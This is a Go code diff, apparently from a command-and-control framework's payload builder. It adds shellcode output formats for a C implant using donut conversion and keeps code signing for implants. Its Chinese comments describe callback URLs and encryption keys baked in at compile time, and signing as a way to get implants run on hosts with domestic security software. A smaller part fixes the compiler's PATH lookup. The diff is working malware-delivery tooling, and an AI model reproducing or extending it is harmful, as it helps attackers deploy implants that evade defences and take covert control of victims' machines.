@@ -400,8 +400,24 @@ func (b *Builder) Build(opts BuildOptions) (*BuildResult, error) {
 		}
 		result.Format = opts.Format
 		result.BuildTime = time.Now()
+		// v1.5.0（issue #22）：C 植入端支持 shellcode 交付（shellcode / shellcode_bin）。
+		// C 模板编译产物只有几十 KB，donut 转换后仍远小于 Go 载荷（Go 要先编出
+		// 5–7MB 的完整 exe 再转 shellcode）。C 端的回连地址/密钥是编译期写进模板的
+		// （{{SERVER_URL}} / {{ENCRYPTION_KEY}}），转成 shellcode 后即使读不到尾部
+		// 配置块也能正常上线。
+		if opts.Format == "shellcode" || opts.Format == "shellcode_bin" || opts.Format == "shellcode_hex" {
+			sc, scErr := b.generateShellcodeWithDonut(result.Binary, opts.Arch, "")
+			if scErr != nil {
+				return nil, fmt.Errorf("failed to generate C shellcode: %v", scErr)
+			}
+			result.Binary = sc
+			result.Shellcode = sc
+			result.ShellcodeHex = hex.EncodeToString(sc)
+			result.ShellcodeBase64 = base64.StdEncoding.EncodeToString(sc)
+		}
 		// C 植入端同样是 Windows PE：走同一套可选代码签名（未签名的新 PE 在国产
 		// 安全软件主机上会被拒绝执行，见 sign.go 顶部说明）。
+		// 注意：shellcode 类格式在 signIfNeeded 里会被跳过（不是 PE 交付物）。
 		if len(result.Binary) > 0 {
 			if signed, signRes, serr := b.signIfNeeded(result.Binary, opts.Format, opts.SignEnabled); serr != nil {
 				return nil, serr
@@ -1530,8 +1546,12 @@ func extIfWindows(binName string) string {
 
 // buildCExecutable 编译 C 植入端并追加配置块。
 func (b *Builder) buildCExecutable(opts BuildOptions) (*BuildResult, error) {
-	if opts.Format != "exe" && opts.Format != "bin" && opts.Format != "raw" {
-		return nil, fmt.Errorf("C implant supports exe/bin/raw formats, got %s", opts.Format)
+	// v1.5.0（issue #22）：C 植入端也支持 shellcode 交付 —— 先按 exe 编译，
+	// 再由 Build() 的 C 分支用 donut 转成 shellcode（shellcode / shellcode_bin）。
+	switch opts.Format {
+	case "exe", "bin", "raw", "shellcode", "shellcode_bin", "shellcode_hex":
+	default:
+		return nil, fmt.Errorf("C implant supports exe/bin/raw/shellcode/shellcode_bin formats, got %s", opts.Format)
 	}
 
 	srcDir := filepath.Join(b.implantDir, "..", "implant_c")
@@ -1604,6 +1624,11 @@ func (b *Builder) buildCExecutable(opts BuildOptions) (*BuildResult, error) {
 		"-lws2_32", "-lbcrypt", "-ladvapi32"}
 	cmd := exec.Command(gccPath, args...)
 	cmd.Dir = tmpDir
+	// msys2 的 mingw64 gcc 的 cc1.exe 依赖同目录 DLL；若服务端进程的 PATH 里没有
+	// C:\msys64\mingw64\bin，cc1 会以 STATUS_DLL_NOT_FOUND(-1073741701) 直接退出、
+	// 没有任何错误输出（表现为 `C build failed: exit status 1, output: `）。
+	// 这里把 gcc 所在目录前置到子进程 PATH，服务端用什么环境启动都能正常编译。
+	cmd.Env = withPathPrefix(os.Environ(), filepath.Dir(gccPath))
 	if output, err := cmd.CombinedOutput(); err != nil {
 		logging.Error("builder", "C build failed: %v, output: %s", err, string(output))
 		return nil, fmt.Errorf("C build failed: %v", err)
@@ -1652,4 +1677,43 @@ func cQuote(s string) string {
 		}
 	}
 	return b.String()
+}
+
+// withPathPrefix 在环境变量里把 dir 前置到 PATH（大小写不敏感匹配 Windows 的
+// "Path" / "PATH"）；已包含则不重复添加。用于给 msys2 mingw gcc 子进程补
+// DLL 搜索路径，修复 cc1.exe 因缺 PATH 而静默退出（issue #22 排查中发现）。
+func withPathPrefix(env []string, dir string) []string {
+	dir = strings.TrimSpace(dir)
+	if dir == "" {
+		return env
+	}
+	out := make([]string, 0, len(env)+1)
+	replaced := false
+	for _, kv := range env {
+		if len(kv) >= 5 && strings.EqualFold(kv[:5], "PATH=") {
+			cur := kv[5:]
+			has := false
+			for _, p := range strings.Split(cur, string(os.PathListSeparator)) {
+				if p != "" && strings.EqualFold(filepath.Clean(p), filepath.Clean(dir)) {
+					has = true
+					break
+				}
+			}
+			if !has {
+				if cur == "" {
+					cur = dir
+				} else {
+					cur = dir + string(os.PathListSeparator) + cur
+				}
+			}
+			out = append(out, "PATH="+cur)
+			replaced = true
+			continue
+		}
+		out = append(out, kv)
+	}
+	if !replaced {
+		out = append(out, "PATH="+dir)
+	}
+	return out
 }
